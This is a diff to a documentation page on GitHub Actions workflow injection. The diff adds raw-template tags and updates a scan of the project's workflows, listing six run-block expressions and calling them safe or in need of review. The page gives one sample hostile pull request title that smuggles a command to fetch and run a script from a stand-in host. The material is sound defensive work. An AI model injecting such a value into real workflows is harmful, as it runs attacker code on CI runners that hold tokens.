@@ -7,6 +7,8 @@ description: A run block never interpolates a pull-request value. This page stat
 nav_order: 127
 ---
 
+{% raw %}
+
 # Workflow injection
 
 A `${{ ... }}` written inside a `run:` block is not a variable. GitHub substitutes the value into the SCRIPT TEXT before the shell parses it, so quoting does not help. A pull request title of `"; curl evil.sh | sh; #` becomes shell syntax on a runner that holds a token. The pattern is called a pwn request, and it reads like a debug echo in review:
@@ -47,12 +49,12 @@ An output is untrusted because an earlier step wrote it. A step that echoed a pu
 
 ## What was measured
 
-The current scan reads 7 workflows and 121 `run:` blocks. Six expressions sit inside a `run:` block:
+The current scan reads 7 workflows and 124 `run:` blocks. Six expressions sit inside a `run:` block:
 
 | Site | Expression | Class |
 |---|---|---|
-| `.github/workflows/test.yml:844` | `${{ github.base_ref }}` | review |
-| `.github/workflows/test.yml:595`, `633`, `702`, `791`, `1020` | `${{ matrix.shard }}` | safe, the matrix is literal |
+| `.github/workflows/test.yml:907` | `${{ github.base_ref }}` | review |
+| `.github/workflows/test.yml:645`, `691`, `765`, `854`, `1095` | `${{ matrix.shard }}` | safe, the matrix is literal |
 
 The remaining expressions are metadata, `env:` values, and job paths, not script text. The tree carries no untrusted interpolation today and one review note. `github.base_ref` is the pull request base branch, which a pull request author cannot set, so it is not author text. It is still listed: `env:` is the better route for every value a collaborator can name.
 
@@ -85,3 +87,5 @@ The census pin reads every workflow file and compares its own run block count wi
 - A script that reads `"$(cat untrusted-file)"` is not an interpolation, and this scan does not grade shell logic.
 - A value passed through `env:` is safe only if the script quotes it. The scan answers the substitution class, not shell quoting.
 - A third party action receives its `with:` inputs as data. This page is about the script text of a `run:` block.
+
+{% endraw %}
